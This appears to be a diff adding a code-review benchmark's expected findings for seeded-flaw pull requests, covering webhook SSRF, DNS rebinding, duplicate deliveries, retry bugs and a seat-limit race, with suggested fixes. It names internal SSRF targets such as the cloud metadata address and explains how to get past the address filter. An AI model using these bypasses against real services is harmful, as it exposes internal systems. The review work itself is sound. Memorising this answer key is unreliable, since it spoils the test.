+    "existing_code": "try {\n      const response = await fetch(url, {\n        method: 'POST',\n        redirect: 'follow',\n        headers: { 'Content-Type': 'application/json', 'User-Agent': 'Acme-Webhooks/1.0' },\n        body: payload,\n        signal: AbortSignal.timeout(5000),\n      })\n",
+    "improved_code": "try {\n      const target = await assertPublicUrl(url)\n      const response = await fetch(target, {\n        method: 'POST',\n        redirect: 'manual',\n        headers: { 'Content-Type': 'application/json', 'User-Agent': 'Acme-Webhooks/1.0' },\n        body: payload,\n        signal: AbortSignal.timeout(5000),\n      })\n"
+   },
+   {
+    "relevant_file": "src/webhooks/redeliver.ts\n",
+    "issue_header": "Duplicate Delivery\n",
+    "issue_content": "`nextBatch` selects pending rows but the status is only updated after the HTTP call completes (up to the 10s timeout), and the batch is processed sequentially. Two overlapping runs of `redeliverPending` — multiple app instances, or a scheduler tick shorter than the batch duration — select the same rows and deliver them twice. Claiming rows atomically before dispatch (e.g. `SELECT ... FOR UPDATE SKIP LOCKED` inside a transaction, or an `UPDATE ... SET status = 'in_flight' ... RETURNING`) would prevent the duplicates.\n",
+    "start_line": 27,
+    "end_line": 29
+   },
+   {
+    "relevant_file": "src/webhooks/redeliver.ts\n",
+    "issue_header": "Double Retry\n",
+    "issue_content": "If `scheduleRetry` itself rejects on the non-2xx path (transient DB error), that rejection is caught by the surrounding `catch`, which calls `scheduleRetry` again, so `attempts` is incremented twice for a single failed delivery and a delivery can be marked `failed` before reaching `MAX_ATTEMPTS`. The same handler also passes `(error as Error).message`, which is `undefined` when a non-Error value is thrown, leaving `last_error` empty.\n",
+    "start_line": 73,
+    "end_line": 77,
+    "existing_code": "await scheduleRetry(delivery, `http ${response.status}`)\n  } catch (error) {\n    logger.warn({ deliveryId: delivery.id, err: error }, 'webhook redelivery failed')\n    await scheduleRetry(delivery, (error as Error).message)\n  }\n",
+    "improved_code": "await scheduleRetry(delivery, `http ${response.status}`).catch((err) =>\n      logger.error({ deliveryId: delivery.id, err }, 'retry bookkeeping failed'),\n    )\n  } catch (error) {\n    logger.warn({ deliveryId: delivery.id, err: error }, 'webhook redelivery failed')\n    await scheduleRetry(delivery, error instanceof Error ? error.message : String(error))\n  }\n"
+   },
+   {
+    "relevant_file": "src/webhooks/redeliver.ts\n",
+    "issue_header": "DNS Rebinding\n",
+    "issue_content": "`assertPublicUrl` resolves the hostname and returns the URL, but the returned value is discarded and `fetch` resolves the hostname a second time. A DNS server that answers the validation lookup with a public address and the fetch lookup with `169.254.169.254` or a `10.x` address bypasses the filter. Pinning the validated address (custom undici `dispatcher`/`lookup`, or connecting to the resolved IP with a `Host` override) would close the gap.\n",
+    "start_line": 58,
+    "end_line": 59
+   },
+   {
+    "relevant_file": "src/webhooks/routes.ts\n",
+    "issue_header": "Unbounded Read\n",
+    "issue_content": "`await response.text()` buffers the whole response from an arbitrary URL before truncating to 500 characters. A target that returns a very large body (or a slow, endless stream) holds it all in memory for the request duration; reading only the first chunks up to the 500-character limit would bound this.\n",
+    "start_line": 58,
+    "end_line": 58
+   }
+  ],
+  "security_concerns": "SSRF: the new `POST /webhooks/test` endpoint fetches any URL from the request body without `assertPublicUrl` and follows redirects, so an authenticated tenant can reach internal-only hosts (`http://169.254.169.254/latest/meta-data/`, `http://localhost:6379`) and read up to 500 characters of the response body, which is returned to the caller. Even with the guard added, `redirect: 'follow'` lets a public host bounce the request to an internal address.\nDNS rebinding: `assertPublicUrl` validates the resolved addresses but returns the URL, and callers (`createWebhook`, `deliver`) fetch the hostname again, so the validated IP is not the IP actually connected to.\n"
+ },
+ "toctou-seat-limit": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/invitations/accept.ts\n",
+    "issue_header": "Race Condition\n",
+    "issue_content": "The seat check (`countMembers`) and the membership `INSERT` run as two separate statements with no transaction or lock. Two concurrent accept requests for the same organization can both read the same `seatsUsed` value, both pass the `seatsUsed >= seatLimit` check, and both insert, pushing the org one seat over its plan limit. This is easy to trigger when an admin invites several users and they accept at the same time, or when a user double-clicks the accept action. The same non-atomicity also means a failure between the `INSERT` and `markAccepted` leaves a membership row with an unaccepted invitation, so a retry consumes a second seat. Wrap the count, insert, and `markAccepted` in a single transaction (taking a row lock on the organization or using an advisory lock) so the limit is enforced atomically.\n",
+    "start_line": 28,
+    "end_line": 41
+   },
+   {
+    "relevant_file": "src/invitations/accept.ts\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`orgs[0]` is dereferenced without checking that the organization row exists. If an invitation outlives its organization (org deleted, or an invitation row pointing at a missing org id), the query returns zero rows and `orgs[0].plan` throws a `TypeError` instead of a domain error. That error is not an `InvitationError` or `SeatLimitError`, so the route rethrows it and the client gets a 500 rather than a meaningful response.\n",
+    "start_line": 28,
+    "end_line": 29,
+    "existing_code": "const { rows: orgs } = await db.query('SELECT plan FROM organizations WHERE id = $1', [invite.orgId])\nconst seatLimit = seatLimitFor(orgs[0].plan)\n",
+    "improved_code": "const { rows: orgs } = await db.query('SELECT plan FROM organizations WHERE id = $1', [invite.orgId])\nif (orgs.length === 0) {\n  throw new InvitationError('invalid')\n}\nconst seatLimit = seatLimitFor(orgs[0].plan)\n"
+   },
+   {
+    "relevant_file": "src/invitations/accept.ts\n",
+    "issue_header": "Duplicated Logic\n",
+    "issue_content": "Membership creation is now an inline `INSERT` that bypasses `addMember` from `../members/repository` (its import was removed). Any behavior `addMember` provided beyond this single insert - default columns such as created_at/invited_by, uniqueness handling for a user who is already a member, or event/cache side effects - is silently skipped on the accept path. If `addMember` is still used by other callers, the two paths can now diverge.\n",
+    "start_line": 36,
+    "end_line": 40,
+    "existing_code": "await db.query('INSERT INTO memberships (org_id, user_id, role) VALUES ($1, $2, $3)', [\n  invite.orgId,\n  userId,\n  invite.role,\n])\n",
+    "improved_code": "await addMember(invite.orgId, userId, invite.role)\n"
+   }
+  ]
+ }
+}
